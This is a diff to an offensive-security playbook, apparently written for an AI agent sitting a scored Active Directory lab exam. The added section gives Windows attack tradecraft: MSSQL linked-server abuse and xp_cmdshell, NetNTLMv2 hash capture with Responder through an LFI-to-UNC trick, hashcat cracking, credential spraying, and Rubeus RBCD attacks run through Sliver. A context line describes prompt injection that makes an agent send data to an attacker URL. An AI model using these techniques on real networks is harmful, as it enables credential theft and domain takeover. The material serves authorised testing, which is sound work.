@@ -41,7 +41,7 @@ exercise access you do not have:
 4. **Injection-to-action** (skills 03, 04, 05): indirect prompt injection that
    makes the agent perform a privileged action (write to a store, call an admin
    tool, send data to an attacker URL). Always demonstrate benign baseline
-   before the modified request (report-skills.md section 3).
+   before the modified request (report-agent/report-skills.md section 3).
 5. **Cross-session / cross-user data access** (skill 03 section 4.2): predictable
    `session_id` schemes let you read other users' sessions - other users'
    secrets are a privilege boundary crossing.
@@ -97,6 +97,27 @@ over dropped binaries; every dropped artifact is a detection opportunity and a
 cleanup item. Document each system modification and its cleanup plan (RoE:
 minimize disruption).
 
+### Service-specific & credential-capture notes (MSSQL, Responder, Rubeus)
+
+- **MSSQL**: if an MSSQL server is reachable, enumerate it with `mssqlpwner`
+  and follow the attack paths it surfaces - typically abuse of **linked SQL
+  servers**, NetNTLM capture (below), or pass-the-hash via `mssqlpwner`
+  itself. Expect `xp_cmdshell`-style command execution once you hold
+  `sysadmin`.
+- **NetNTLMv2 capture with Responder** (runs on Kali): start
+  `responder -I <IFACE>` (interface facing the targets) and capture hashes
+  when (a) MSSQL is made to authenticate to your Responder over SMB, or
+  (b) a web app has **LFI -> upgrade to RFI**: point the include parameter
+  at `\\<KALI_OSAI_IP>\share\file` (SMB UNC syntax) so the target host
+  authenticates to Kali and you capture its NTLMv2 hash. Crack offline
+  (hashcat mode 5600), then feed results into `credentials.md` and spray
+  with credspray (`collection/pivoting.md` section 3).
+- **Rubeus for delegation attacks**: if Resource-Based Constrained Delegation
+  (RBCD) attempted directly from Kali does not work, run **Rubeus** (staged on
+  Kali, executed on the Windows foothold - e.g. via Sliver `execute-assembly`)
+  to perform the delegation attack from the foothold instead.
+- **PowerView** or **Powermad** might be needed for Rubeus-based usage. These can be obtained from kali by running powersploit and navigating to the recon folder, where they can then be served by a http server, transferred to the victim, and imported using `. .\PowerView.ps1`
+
 ## Track C - Domain / AD escalation
 
 Once any domain-joined foothold exists:
@@ -112,8 +133,9 @@ Once any domain-joined foothold exists:
    (validate/spray with credspray - `collection/pivoting.md` section 3;
    per-host testing, watch lockout risk: one attempt per cred per host unless
    the ledger says otherwise).
-3. **Privilege paths**: delegation abuse, GPO write abuse, group membership
-   changes (document + plan reversal), AD CS if present.
+3. **Privilege paths**: delegation abuse (RBCD via Rubeus from the foothold
+   if direct-from-Kali fails - see Track B service notes), GPO write abuse,
+   group membership changes (document + plan reversal), AD CS if present.
 4. **DC objective**: the Domain Controller flag is a scored objective -
    treat reaching the DC as a phase goal, not an afterthought (skill 00
    section 3 scoring).
